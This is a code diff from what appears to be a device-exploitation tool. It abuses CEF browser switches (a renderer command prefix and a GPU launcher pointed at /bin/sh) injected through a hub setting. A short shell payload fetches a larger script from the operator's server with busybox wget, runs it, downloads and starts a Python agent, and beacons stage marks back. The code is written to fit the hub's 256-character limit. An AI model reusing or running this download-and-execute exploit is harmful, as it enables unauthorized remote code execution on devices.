@@ -31,33 +31,77 @@ GUI_BINARY = "/usr/bin/gui"
 AGENT_SRC = None   # resolved through blobs.path("hub", "agent.py")
 
 
+# The hub stores about 256 characters of command-line switch and silently
+# drops the rest. Measured on a unit: 234 chars came back whole, 297 came back
+# ending mid-word with the `exec` at the end missing. So the switch stays small
+# and everything else lives in a script it fetches.
+# 255 is where the hub actually cuts; 245 leaves room for a long address
+# without letting anything sizeable through unnoticed.
+SWITCH_LIMIT = 245
+
+SCRIPT_PATH = "/tmp/.r"
+
+
 def payload(server, port, cdp_port=9222, gui=GUI_BINARY, flag_path=FLAG_PATH):
-    """The polyglot flag_devtools string: a CEF switch list and a shell script."""
-    url = "http://%s:%d/a" % (server, port)
-    # CEF keeps restarting the renderer this script stands in for, so these
-    # commands run again every few seconds for as long as the payload is in
-    # place. The agent's pidfile is what makes all but the first run a no-op,
-    # so nothing here may disturb a running agent.
-    # One mark, sent after the download and before Python is involved. It
-    # splits the two failures that otherwise look identical: a payload that
-    # never ran, and a payload that ran fine on a hub that can reach us but
-    # whose agent will not start. Seen on a unit in the second state, where
-    # "nothing came back" read as a network problem and was not one.
-    #
-    # No exit codes: `$?` comes back as a literal `$` through the hub's CLI,
-    # which made every mark look like a failure. And no `&`, which would
-    # background the command under /bin/sh.
-    mark = "http://%s:%d/m" % (server, port)
+    """The polyglot flag_devtools string: a CEF switch list and a tiny script.
+
+    All it does is fetch the real script and run it. That keeps this string far
+    below the hub's silent 256-character limit, and means anything added later
+    goes in the script rather than here, where it would be truncated away.
+
+    `--gpu-launcher` is set as well as `--renderer-cmd-prefix`, because a
+    browser with no page open still starts a GPU process - and a unit was found
+    whose browser never draws anything, where a renderer prefix alone can never
+    fire.
+    """
+    url = "http://%s:%d/s" % (server, port)
     script = ";".join([
-        "busybox wget -q -O %s %s" % (AGENT_PATH, url),
-        "busybox wget -q -O /dev/null %s/fetched" % mark,
-        "python3 %s" % AGENT_PATH,
+        "busybox wget -q -O %s %s" % (SCRIPT_PATH, url),
+        "sh %s" % SCRIPT_PATH,
         'exec %s "$@"' % gui,
     ])
-    switches = ["--renderer-cmd-prefix=/bin/sh", "--browser-subprocess-path=%s" % flag_path]
+    switches = ["--renderer-cmd-prefix=/bin/sh", "--gpu-launcher=/bin/sh",
+                "--browser-subprocess-path=%s" % flag_path]
     if cdp_port:
         switches.insert(0, "--remote-debugging-port=%d" % cdp_port)
-    return "%s ;%s;" % (" ".join(switches), script)
+    out = "%s ;%s;" % (" ".join(switches), script)
+    if len(out) > SWITCH_LIMIT:
+        raise ValueError(
+            "the payload is %d characters and the hub keeps about %d, dropping "
+            "the rest without saying so. Put it in the script instead."
+            % (len(out), SWITCH_LIMIT))
+    return out
+
+
+def run_script(server, port, agent_path=AGENT_PATH):
+    """What the switch fetches and runs, where length does not matter.
+
+    Marks that it got here before Python is involved, which splits "the payload
+    never ran" from "it ran and the agent would not start" - two failures that
+    look identical from this end and need opposite fixes.
+
+    Tries more than one Python, because a hub that has none is a real
+    possibility and `python3` missing would otherwise look like silence.
+    """
+    base = "http://%s:%d" % (server, port)
+    return "\n".join([
+        "#!/bin/sh",
+        "busybox wget -q -O /dev/null %s/m/here" % base,
+        # The switch ends with `exec /usr/bin/gui "$@"`, which has never been
+        # checked on anything but one firmware. If that path is wrong the
+        # subprocess dies after this script instead of becoming the browser
+        # child it was meant to be, and the browser may stop spawning them.
+        "[ -x /usr/bin/gui ] || busybox wget -q -O /dev/null %s/m/nogui" % base,
+        "busybox wget -q -O %s %s/a" % (agent_path, base),
+        "busybox wget -q -O /dev/null %s/m/fetched" % base,
+        "for p in python3 python /usr/bin/python3 /usr/bin/python; do",
+        "  command -v $p >/dev/null 2>&1 || continue",
+        "  busybox wget -q -O /dev/null %s/m/python" % base,
+        "  $p %s && exit 0" % agent_path,
+        "done",
+        "busybox wget -q -O /dev/null %s/m/nopython" % base,
+        "",
+    ])
 
 
 def plain_switches(cdp_port=9222):
@@ -276,6 +320,10 @@ class _Handler(BaseHTTPRequestHandler):
                 data = f.read()
             self.ctl.note("%s downloaded %s (%s)" % (peer, name, util.human(len(data))))
             self._send(data, "application/octet-stream")
+        elif path == "/s":
+            # the real script: the switch only has room to fetch this
+            self.ctl.note("%s fetched the script - the payload is running" % peer)
+            self._send(self.ctl.run_script(), "text/plain")
         elif path.startswith("/m/"):
             self.ctl.mark(peer, path)
             self._send("ok")
@@ -407,6 +455,9 @@ class Control:
                    .replace("__HUBID__", self.hub_host)
                    .replace("__RUNID__", self.runid))
 
+    def run_script(self):
+        return run_script(self.advertise, self.port)
+
     def payload(self, cdp_port=9222, gui=GUI_BINARY):
         return payload(self.advertise, self.port, cdp_port=cdp_port, gui=gui)
 
@@ -485,12 +536,25 @@ class Control:
         Only sent once, after the agent is downloaded. Its value is that it
         arrives at all: the hub ran our script and reached this machine.
         """
+        meaning = {
+            "here": "the payload ran: a renderer or the GPU process started our "
+                    "shell, and the hub can reach this computer",
+            "fetched": "the agent was downloaded",
+            "python": "a Python was found and is being tried",
+            "nogui": "/usr/bin/gui is NOT on this hub, so the switch cannot hand "
+                     "the process back to the browser - the exec at the end of it "
+                     "names the wrong binary on this firmware",
+            "nopython": "NO PYTHON on this hub - the agent cannot run, and that "
+                        "is the whole problem, not the network",
+        }
         stage = path.strip("/").split("/")[-1]
         with self._lock:
             first = stage not in [s for s, _ in self.stages]
             self.stages.append((stage, ""))
-        if first:
-            util.ok("the payload ran on the hub and got as far as '%s'" % stage)
+        if not first:
+            return
+        say = util.fail if stage == "nopython" else util.ok
+        say("the hub says: %s" % meaning.get(stage, stage))
 
     def spawn_renderer_on(self, host, cdp_port=9222):
         """Get a renderer to exist, so there is something to prefix.
